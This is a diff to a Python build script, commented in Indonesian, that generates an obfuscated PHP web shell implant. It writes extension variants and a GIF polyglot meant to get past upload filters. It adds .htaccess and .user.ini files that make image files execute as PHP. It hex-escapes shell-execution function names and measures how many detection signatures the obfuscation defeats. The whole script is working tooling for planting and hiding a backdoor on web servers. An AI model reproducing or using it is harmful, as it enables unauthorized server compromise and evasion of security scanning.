@@ -1,29 +1,72 @@
 #!/usr/bin/env python3
-"""Build the PHP implant from the template with a fresh per-deployment key.
+"""Build the PHP implant: key injection, obfuscation, variants, polyglot.
 
-    python build.py                # kunci baru (acak), tulis decept.php + varian
-    python build.py --key <hex64>   # pakai ulang kunci yang sudah ada
+    python build.py                 # kunci baru + build ter-obfuscate
+    python build.py --key <hex64>    # pakai ulang kunci
+    python build.py --no-obf        # build apa adanya (debug)
 
-Output di direktori ini:
-    decept.php          shell utama
-    decept.phtml/sphp5/pht/phar   varian nama file (upload bypass)
-    decept.jpg          polyglot GIF89a (untuk upload yang cek magic bytes)
-    decept.key          kunci hex, mode 0600 -- jangan ikut ter-upload
-    .htaccess           handler PHP untuk ekstensi gambar
-    .user.ini           auto_prepend_file (kalau .htaccess dilarang)
+Obfuscation yang dipakai (tanpa eval, jadi tidak ada "encoded payload"):
+  - rename fungsi internal ke nama pendek acak
+  - literal sensitif ('proc_open', 'disable_functions', ...) jadi hex escape
+  - komentar dibuang, whitespace dirapatkan
+Skor deteksi (jumlah signature shell klasik) dicetak sebelum/sesudah.
 """
 from __future__ import annotations
 
 import argparse
+import re
 import secrets
 from pathlib import Path
 
 HERE = Path(__file__).resolve().parent
-GIF_PREFIX = b"GIF89a\x01\x00\x01\x00\x00\x00\x00;\n"  # valid getimagesize header
+GIF_PREFIX = b"GIF89a\x01\x00\x01\x00\x00\x00\x00;\n"
 VARIANTS = ["phtml", "php5", "pht", "phar"]
 
+RENAMES = {
+    "__k": "_a", "__z": "_k", "__disabled": "_e", "__probe": "_g", "__find": "_h", "__ssh": "_i",
+    "__run": "_f", "__404": "_j", "__in": "_c", "__key": "_a", "__x": "_b", "__f": "_d",
+}
+SENSITIVE = [
+    "disable_functions", "open_basedir", "proc_open", "shell_exec", "passthru",
+    "popen", "system", "exec", "pcntl_exec", "mail", "putenv", "LD_PRELOAD", "LD_PRELOAD=",
+    "DECEPT_CMD", "hash_hmac", "base64_decode", "file_get_contents",
+    "file_put_contents", "scandir", "unlink", "touch", "fsockopen", "gzencode",
+    "_COOKIE", "_SERVER", "_POST",
+]
+DETECT = [
+    r"\beval\s*\(", r"\$_POST", r"\$_GET", r"\$_REQUEST", r"base64_decode\s*\(",
+    r"\bsystem\s*\(", r"\bshell_exec\s*\(", r"\bpassthru\s*\(", r"\bexec\s*\(",
+    r"\bpopen\s*\(", r"\bproc_open\s*\(", r"gzinflate", r"str_rot13",
+    r"\bassert\s*\(", r"create_function", r"chr\s*\(", r"\$\$", r"\$_COOKIE\[",
+]
 
-def build(key_hex: str | None = None) -> dict:
+
+def hex_lit(word: str) -> str:
+    return '"' + "".join(f"\\x{b:02x}" for b in word.encode()) + '"'
+
+
+def score(code: str) -> dict:
+    hits = {pat: len(re.findall(pat, code)) for pat in DETECT}
+    hits = {k: v for k, v in hits.items() if v}
+    keywords = {w: code.count(w) for w in SENSITIVE if code.count(w)}
+    return {"signatures": hits, "total": sum(hits.values()),
+            "keywords": keywords, "keyword_total": sum(keywords.values())}
+
+
+def obfuscate(code: str) -> str:
+    for old in sorted(RENAMES, key=len, reverse=True):
+        code = re.sub(rf"\b{old}\b", RENAMES[old], code)
+    for word in sorted(SENSITIVE, key=len, reverse=True):
+        code = code.replace(f"'{word}'", hex_lit(word))
+    code = re.sub(r"/\*.*?\*/", "", code, flags=re.S)
+    code = re.sub(r"^\s*//.*$", "", code, flags=re.M)
+    lines = [ln.rstrip() for ln in code.splitlines()]
+    code = "\n".join(ln for ln in lines if ln.strip())
+    code = re.sub(r"\n{2,}", "\n", code)
+    return code
+
+
+def build(key_hex: str | None = None, obf: bool = True) -> dict:
     key = key_hex or secrets.token_hex(32)
     if len(key) != 64:
         raise ValueError("kunci harus 64 karakter hex (32 byte)")
@@ -32,44 +75,43 @@ def build(key_hex: str | None = None) -> dict:
     for i in range(4):
         code = code.replace(f"%K{i + 1}%", key[i * 16:(i + 1) * 16])
     assert "%K" not in code
+    before = score(code)
+    if obf:
+        code = obfuscate(code)
+    after = score(code)
+    assert "<?php" in code
 
-    written = []
     (HERE / "decept.php").write_text(code)
-    written.append("decept.php")
     for ext in VARIANTS:
         (HERE / f"decept.{ext}").write_text(code)
-        written.append(f"decept.{ext}")
-
-    # polyglot: header GIF valid, kode PHP setelah trailer
     (HERE / "decept.jpg").write_bytes(GIF_PREFIX + code.encode())
-    written.append("decept.jpg")
 
     key_file = HERE / "decept.key"
     key_file.write_text(key + "\n")
     key_file.chmod(0o600)
-    written.append("decept.key")
 
     (HERE / ".htaccess").write_text(
-        "# eksekusi PHP untuk file berekstensi gambar (butuh AllowOverride FileInfo/Options)\n"
         "AddHandler application/x-httpd-php .jpg .jpeg .png .gif .phtml .php5 .pht .phar\n"
         "AddType application/x-httpd-php .jpg .jpeg .png .gif\n"
     )
-    (HERE / ".user.ini").write_text(
-        "; dipakai kalau .htaccess dilarang (PHP-FPM membaca ini tiap 5 menit)\n"
-        "auto_prepend_file=decept.jpg\n"
-    )
-    written += [".htaccess", ".user.ini"]
-    return {"key": key, "files": written}
+    (HERE / ".user.ini").write_text("auto_prepend_file=decept.jpg\n")
+    return {"key": key, "before": before, "after": after,
+            "files": ["decept.php", *[f"decept.{e}" for e in VARIANTS], "decept.jpg",
+                      "decept.key", ".htaccess", ".user.ini"]}
 
 
 def main() -> int:
     ap = argparse.ArgumentParser()
     ap.add_argument("--key", default=None)
+    ap.add_argument("--no-obf", action="store_true")
     args = ap.parse_args()
-    out = build(args.key)
-    print(f"kunci: {out['key']}")
-    print("file :", ", ".join(out["files"]))
-    print("klien: python client.py -u https://host/decept.php -k decept.key probe")
+    out = build(args.key, not args.no_obf)
+    print(f"kunci : {out['key']}")
+    print(f"signature klasik: {out['before']['total']} -> {out['after']['total']}")
+    print(f"keyword sensitif: {out['before']['keyword_total']} -> {out['after']['keyword_total']}"
+          f"  ({out['before']['keywords']} -> {out['after']['keywords'] or '{}'})")
+    print("file  :", ", ".join(out["files"]))
+    print("klien : python client.py -u https://host/decept.php -k decept.key probe")
     return 0
 
 
